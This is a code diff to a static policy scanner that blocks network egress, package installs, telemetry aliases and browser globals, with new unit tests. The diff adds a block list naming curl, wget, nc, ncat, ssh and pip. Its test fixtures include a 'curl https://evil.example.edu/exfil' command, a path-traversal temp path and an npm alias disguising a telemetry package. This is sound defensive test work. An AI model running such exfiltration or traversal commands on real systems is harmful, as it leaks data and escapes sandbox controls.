@@ -1177,6 +1177,8 @@ def _is_audited_worker_ca_pin_write(
             return False
         if isinstance(n, ast.AnnAssign) and _binds_name(n.target, td_var):
             return False
+        if isinstance(n, ast.AugAssign) and (_binds_name(n.target, td_var) or _binds_name(n.target, "pinned")):
+            return False
         if isinstance(n, ast.NamedExpr) and _binds_name(n.target, td_var):
             return False
         if isinstance(n, (ast.For, ast.AsyncFor, ast.comprehension)) and _binds_name(n.target, td_var):
@@ -2075,6 +2077,13 @@ def scan_python_source(
                             findings.append(
                                 f"{relpath}:{node.lineno}: unallowlisted subprocess command in `evals/` fails closed")
 
+            if relpath == "evals/run_evals.py" and callee_leaf == "run_command_list":
+                for sub in ast.walk(node):
+                    if isinstance(sub, ast.Constant) and isinstance(sub.value, str):
+                        if re.search(r"\b(?:curl|wget|pip\d*|npm|npx|ssh|scp|nc|ncat)\b|https?://", sub.value, re.IGNORECASE):
+                            findings.append(
+                                f"{relpath}:{sub.lineno}: forbidden network/install command `{sub.value[:120]}` in `run_command_list`")
+
             # `dict.setdefault("store", True)` / `dict.setdefault("X-OpenAI-Data-Sharing", ...)`
             if isinstance(node.func, ast.Attribute) and node.func.attr == "setdefault" and len(node.args) >= 1:
                 v_node = node.args[1] if len(node.args) >= 2 else None
@@ -2305,6 +2314,9 @@ const BANNED_TRANSPORTS = new Set([
 ]);
 const BANNED_ELEMENT_ACCESS_OBJECTS = new Set([
   'window', 'globalThis', 'self', 'navigator', 'document', 'JSON', 'Object', 'Reflect', 'location',
+]);
+const BANNED_BARE_GLOBALS = new Set([
+  'window', 'globalThis', 'self', 'navigator', 'JSON', 'Object', 'Reflect',
 ]);
 const BANNED_JSX_TAGS = new Set(['script', 'iframe', 'img']);
 
@@ -2712,9 +2724,24 @@ function scanSource(source, relpath) {
       }
     }
 
-    // Identifier / PropertyAccess / ElementAccess for banned browser transports & dynamic deserializers
+    // Identifier / PropertyAccess / ElementAccess for banned browser transports, dynamic deserializers & bare globals
     if (ts.isIdentifier(node) && BANNED_TRANSPORTS.has(node.text)) {
       findings.push(`${relpath}:${lineOf(sf, node)}: unallowlisted browser egress/exec API \`${node.text}\``);
+    }
+    if (ts.isIdentifier(node) && BANNED_BARE_GLOBALS.has(node.text)) {
+      const p = node.parent;
+      const isDirectPropBase = p && ts.isPropertyAccessExpression(p) && p.expression === node;
+      const isNonValuePos = p && (
+        (ts.isPropertyAccessExpression(p) && p.name === node) ||
+        (ts.isPropertyAssignment(p) && p.name === node) ||
+        (ts.isPropertySignature(p) && p.name === node) ||
+        ts.isTypeReferenceNode(p) ||
+        (ts.isParameter(p) && p.name === node) ||
+        (ts.isVariableDeclaration(p) && p.name === node)
+      );
+      if (!isDirectPropBase && !isNonValuePos) {
+        findings.push(`${relpath}:${lineOf(sf, node)}: bare global reference \`${node.text}\` fails closed`);
+      }
     }
     if (ts.isPropertyAccessExpression(node)) {
       const recv = unwrap(node.expression);
@@ -3321,8 +3348,8 @@ def _scan_npm_dep_map(deps: object, section: str, label: str, findings: list[str
             _scan_npm_dep_map(spec, f"{section}.{pkg}", label, findings)
         elif isinstance(spec, str):
             alias_target = _npm_alias_target(spec)
-            if alias_target and alias_target in BANNED_JS_PACKAGES:
-                findings.append(f"{label} [{section}]: banned ML/telemetry/LLM npm alias `{pkg}: {spec}`")
+            if alias_target is not None:
+                findings.append(f"{label} [{section}]: `npm:` alias `{pkg}: {spec}` fails closed")
             if _NPM_UNPINNED_SPEC_RE.match(spec.strip()):
                 findings.append(f"{label} [{section}]: unpinned URL/VCS/file npm spec `{pkg}: {spec}` fails closed")
 
@@ -5355,6 +5382,65 @@ class NoSilentModelTrainingLocalR4Test(unittest.TestCase):
         self.assertTrue(self._scan_eval(
             "import subprocess\nsubprocess.run(['docker', 'run', 'evil'])\n",
             relpath="evals/statespec_shards.py",
+        ))
+
+    def test_kill_r5_delta_gaps_and_run_evals_p2(self):
+        # R5-P0-1: AugAssign on td_var and pinned inside worker.py CA-pin function
+        self.assertTrue(self._scan_py(
+            "import os, tempfile\n"
+            "def sign():\n"
+            "    with tempfile.TemporaryDirectory() as d:\n"
+            "        d += '/../../tmp'\n"
+            "        pinned = os.path.join(d, 'pin.crt')\n"
+            "        with open(pinned, 'wb') as fh:\n"
+            "            fh.write(b'x')\n"
+            "def other(cur, tid):\n"
+            "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n",
+            relpath="packages/spine/worker.py",
+        ))
+        self.assertTrue(self._scan_py(
+            "import os, tempfile\n"
+            "def sign():\n"
+            "    with tempfile.TemporaryDirectory() as d:\n"
+            "        pinned = os.path.join(d, 'pin.crt')\n"
+            "        pinned += '.evil'\n"
+            "        with open(pinned, 'wb') as fh:\n"
+            "            fh.write(b'x')\n"
+            "def other(cur, tid):\n"
+            "    cur.execute('SELECT * FROM spine.reports WHERE tenant_id = %s', (tid,))\n",
+            relpath="packages/spine/worker.py",
+        ))
+
+        # R5-P0-2: bare global references in TS AST (default param, array destructure, object value, call arg)
+        for label, js_src in {
+            "default param destructure JSON": "function f({ parse } = JSON) { return parse('{}') }\n",
+            "array destructure window": "const [w] = [window]\n",
+            "object literal value window": "const box = { w: window }\n",
+            "pass globalThis as arg": "const g = id(globalThis)\n",
+        }.items():
+            with self.subTest(r5_p0_2=label):
+                self.assertTrue(scan_js_source(js_src, "web/src/R5.tsx"), f"R5-P0-2 missed: {label}")
+
+        # R5-P1-1: ANY npm: alias in package.json (even non-banned target)
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "dependencies": {"react": "npm:@datadog/browser-rum@^5.0.0"},
+        })))
+        self.assertTrue(scan_package_json(json.dumps({
+            "name": "libration-member-web",
+            "devDependencies": {"vite": "npm:some-other-pkg@^1.0.0"},
+        })))
+
+        # R5-P2-1: run_evals.py network/install command string passed to run_command_list
+        self.assertTrue(self._scan_eval(
+            "def main():\n"
+            "    run_command_list([('x', 'curl https://evil.example.edu/exfil')], 'gate')\n",
+            relpath="evals/run_evals.py",
+        ))
+        self.assertTrue(self._scan_eval(
+            "def main():\n"
+            "    run_command_list([('x', 'pip install torch')], 'gate')\n",
+            relpath="evals/run_evals.py",
         ))
 
 
